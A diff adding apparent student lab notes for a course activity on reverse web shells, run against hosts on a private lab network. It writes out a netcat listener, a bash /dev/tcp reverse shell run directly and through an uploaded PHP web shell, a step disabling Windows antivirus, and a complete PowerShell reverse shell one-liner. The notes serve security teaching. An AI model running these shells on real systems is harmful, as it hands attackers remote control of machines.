@@ -78,3 +78,63 @@ weevely-fixed http://10.0.5.25/upload/nydia.php 1Tookie
 
 
 # Class Activity 8.2 - Reverse Web Shells
+
+* Bash Reverse Shell on Linux
+    * Login to sec335-rocky(10.0.17.200) from kali using ssh and your cyber.local credentials.
+    * Determine your IP address for your kali vm's eth0
+
+```
+ip a
+```
+
+10.0.17.31
+
+   * On Kali, Create a nc listener on 4449/tcp
+
+```
+nc -nlvp 4449
+```
+
+   * On Rocky Use a native bash reverse shell to connect back to your listener
+
+```
+/bin/bash -i >& /dev/tcp/10.0.17.31/4449 0>&1
+```
+
+* Interact with sec335-rocky over your kali nc session.
+
+* start a wireshark capture and do a couple commands
+
+<img width="818" height="323" alt="image" src="https://github.com/user-attachments/assets/08e60cf7-61bb-468e-b6c6-c550ec7f3157" />
+
+* now for on pippin...
+
+* start a listening session on kali
+
+```
+nc -nlvp 4449
+```
+
+* on the php file from previous assignments 
+
+```
+/bin/bash -i >& /dev/tcp/10.0.17.31/4449 0>&1
+```
+
+* it will connect and you can do commands!
+
+<img width="715" height="677" alt="image" src="https://github.com/user-attachments/assets/9bb592fb-b99c-42e1-9e2a-f82e0e258e9d" />
+
+
+* Windows Powershell Reverse Shell
+
+
+* turn off windows virus and threat protection
+
+<img width="863" height="625" alt="image" src="https://github.com/user-attachments/assets/9025d3a2-7903-402b-a1b3-595a0f056faf" />
+
+* in the windows command prompt
+
+```
+powershell -c "$client = New-Object System.Net.Sockets.TCPClient(‘10.0.17.28’,4449); $stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0}; while(($i = $stream.Read($bytes, 0, $bytes.length)) -ne 0){;$data= (New-Object -TypeName System.Text.ASCIIENcoding).GetString($bytes,0,$i);$sendback = (iex $data 2>&1 | Out-String);$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
+```
